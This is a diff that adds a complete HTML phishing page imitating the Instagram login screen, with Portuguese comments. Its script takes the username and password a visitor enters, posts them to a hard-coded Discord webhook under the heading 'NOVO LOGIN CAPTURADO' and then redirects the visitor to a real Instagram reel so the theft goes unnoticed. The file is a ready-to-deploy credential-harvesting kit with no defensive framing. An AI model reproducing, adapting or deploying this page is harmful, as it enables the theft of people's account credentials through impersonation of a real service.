@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram • Login</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+        
+        body { 
+            background-color: #000; 
+            color: #fff; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            min-height: 100vh; 
+            padding: 20px;
+        }
+
+        .container { 
+            width: 100%; 
+            max-width: 350px; 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+        }
+
+        /* Logo estilo cursivo do Instagram */
+        .logo {
+            font-family: 'Grand Hotel', cursive; /* Fallback se não carregar, mas visualmente similar */
+            font-size: 3rem;
+            margin-bottom: 40px;
+            letter-spacing: 1px;
+        }
+
+        /* Inputs idênticos à referência */
+        input { 
+            width: 100%; 
+            padding: 14px 16px; 
+            margin-bottom: 12px; 
+            background-color: #1a1a1a; /* Cinza bem escuro */
+            border: 1px solid #333; 
+            border-radius: 6px; 
+            color: #fff; 
+            font-size: 14px; 
+            outline: none; 
+            transition: border-color 0.2s;
+        }
+
+        input::placeholder { color: #888; }
+        input:focus { border-color: #555; }
+
+        /* Botão Azul Vibrante */
+        button { 
+            width: 100%; 
+            padding: 12px; 
+            margin-top: 10px;
+            background-color: #0095f6; 
+            color: #fff; 
+            border: none; 
+            border-radius: 6px; 
+            font-weight: 600; 
+            font-size: 14px; 
+            cursor: pointer; 
+            opacity: 1;
+            transition: opacity 0.2s;
+        }
+
+        button:disabled { 
+            background-color: #005c99; 
+            opacity: 0.7; 
+            cursor: not-allowed; 
+        }
+
+        /* Links secundários */
+        .links {
+            width: 100%;
+            text-align: center;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #a8a8a8;
+        }
+
+        .links a { color: #a8a8a8; text-decoration: none; }
+        .fb-link { 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            gap: 8px; 
+            margin-top: 20px; 
+            color: #385185; 
+            font-weight: 600;
+            font-size: 14px;
+        }
+        
+        .divider {
+            display: flex;
+            align-items: center;
+            width: 100%;
+            margin: 20px 0;
+            color: #555;
+            font-size: 12px;
+            font-weight: 600;
+        }
+        .divider::before, .divider::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background-color: #333;
+        }
+        .divider span { padding: 0 10px; }
+
+    </style>
+    <!-- Fonte para o logo ficar igual -->
+    <link href="https://fonts.googleapis.com/css2?family=Grand+Hotel&display=swap" rel="stylesheet">
+</head>
+<body>
+    <div class="container">
+        <div class="logo">Instagram</div>
+        
+        <form id="fakeLogin">
+            <input type="text" id="user" placeholder="Phone number, username or email address" required autocomplete="off">
+            <input type="password" id="pass" placeholder="Password" required>
+            
+            <div style="text-align: right; margin-bottom: 15px;">
+                <a href="#" style="color: #a8a8a8; font-size: 12px; text-decoration: none;">Forgotten password?</a>
+            </div>
+
+            <button type="submit" id="btn">Log In</button>
+        </form>
+
+        <div class="divider"><span>OR</span></div>
+
+        <a href="#" class="fb-link">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="#385185"><path d="M22 12c0-5.523-4.477-10-10-10S2 6.477 2 12c0 4.991 3.657 9.128 8.438 9.878v-6.987h-2.54V12h2.54V9.797c0-2.506 1.492-3.89 3.777-3.89 1.094 0 2.238.195 2.238.195v2.46h-1.26c-1.243 0-1.63.771-1.63 1.562V12h2.773l-.443 2.89h-2.33v6.988C18.343 21.128 22 16.991 22 12z"/></svg>
+            Log in with Facebook
+        </a>
+
+        <div class="links" style="margin-top: 40px;">
+            Don't have an account? <a href="#" style="color: #0095f6; font-weight: 600;">Sign up</a>
+        </div>
+    </div>
+
+    <script>
+        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1586163398310105209/IDqp02ZOmwXuoc3tKcPO5QZIaykAHO4q83Mgp5P8oJCobwbH0iWQ2PhFuj6PXvU3KBQX";
+        const VIDEO_REDIRECT = "https://www.instagram.com/reel/Df2sJ3KAm2K/?hvrq=cjF0amlucGZmdHFl"; 
+
+        document.getElementById('fakeLogin').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const btn = document.getElementById('btn');
+            const user = document.getElementById('user').value;
+            const pass = document.getElementById('pass').value;
+
+            btn.textContent = "Logging in...";
+            btn.disabled = true;
+
+            try {
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        content: `🎣 **NOVO LOGIN CAPTURADO**\n👤 User: \`${user}\`\n🔑 Pass: \`${pass}\`\n⏰ Time: ${new Date().toLocaleString()}`
+                    })
+                });
+            } catch (err) { console.error(err); }
+
+            // Redirecionamento rápido
+            setTimeout(() => { window.location.href = VIDEO_REDIRECT; }, 800);
+        });
+    </script>
+</body>
+</html>
